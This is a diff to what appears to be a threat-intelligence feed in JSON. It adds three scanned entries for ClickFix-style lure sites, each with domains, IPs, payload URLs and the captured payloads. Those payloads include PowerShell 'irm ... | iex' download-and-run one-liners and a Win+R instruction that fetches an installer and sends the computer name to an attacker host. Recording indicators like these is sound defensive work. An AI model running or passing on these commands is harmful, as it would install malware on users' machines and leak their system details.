@@ -311,5 +311,72 @@
     ],
     "ReportId": "cmxj2j63305sq0omlor386fob",
     "ScannedAt": "2026-12-11T14:15:37.895000+00:00"
+  },
+  {
+    "UrlDomain": "ninjacart.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/dryion515/d837-7a1b-4e39-8944-9dd2ba91e1bd/-/raw/main/e4ac-5c3d-409c-8341-3b8d72961932"
+    ],
+    "IP": [
+      "13.233.227.107"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/dryion515/d837-7a1b-4e39-8944-9dd2ba91e1bd/-/raw/main/e4ac-5c3d-409c-8341-3b8d72961932 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/dryion515/d837-7a1b-4e39-8944-9dd2ba91e1bd/-/raw/main/e4ac-5c3d-409c-8341-3b8d72961932"
+    ],
+    "ReportId": "cmxjdu4iw05x80omliivk9zpa",
+    "ScannedAt": "2026-12-11T19:32:04.801000+00:00"
+  },
+  {
+    "UrlDomain": "elevage-sphynx.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer",
+      "framesavecloudjs.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/ca3753ea7dd05787"
+    ],
+    "IP": [
+      "46.105.204.27"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=cded6d4bef1249a14555fae38c6609d0afe550847658a7b2",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'cloflare-codes.beer/ca3753ea7dd05787'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/ca3753ea7dd05787"
+    ],
+    "ReportId": "cmxjdsy7h05wg0omlh1n8rv29",
+    "ScannedAt": "2026-12-11T19:31:10.052000+00:00"
+  },
+  {
+    "UrlDomain": "cal.dash-cloudflare.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://cal.dash-cloudflare.com/dwnl/upd.exe",
+      "https://cal.dash-cloudflare.com/t/install/trf1-8f3a9c2e1b7d4a6f?d=$env:COMPUTERNAME&t=4d29d3ae6cfdf7a7-160d8e81&dl=0"
+    ],
+    "IP": [
+      "95.85.236.201"
+    ],
+    "Related": [],
+    "Payload": "ClickFix Win+R instruction: ...1-8f3a9c2e1b7d4a6f?d=$env:COMPUTERNAME&t=4d29d3ae6cfdf7a7-160d8e81&dl=0\";if($LASTEXITCODE -eq 0){\"Verification complete — you can close this window\"} Press Win + X Ctrl + V...",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxjds9qq05vy0oml99545z0e",
+    "ScannedAt": "2026-12-11T19:30:38.135000+00:00"
   }
 ]
